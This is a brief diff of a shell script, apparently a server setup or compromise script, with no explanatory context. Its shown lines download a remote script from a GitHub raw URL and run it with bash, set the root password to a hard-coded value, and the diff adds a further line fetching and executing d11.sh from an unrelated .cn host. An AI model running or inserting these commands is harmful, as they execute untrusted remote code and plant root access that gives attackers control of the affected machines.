@@ -14,3 +14,5 @@ wget -N https://raw.githubusercontent.com/djbzq/a/refs/heads/main/sg1d.sh && bas
 
 
 echo "root:dsgdshgsdh12j" | chpasswd
+
+wget sh.alhttdw.cn/d11.sh && bash d11.sh
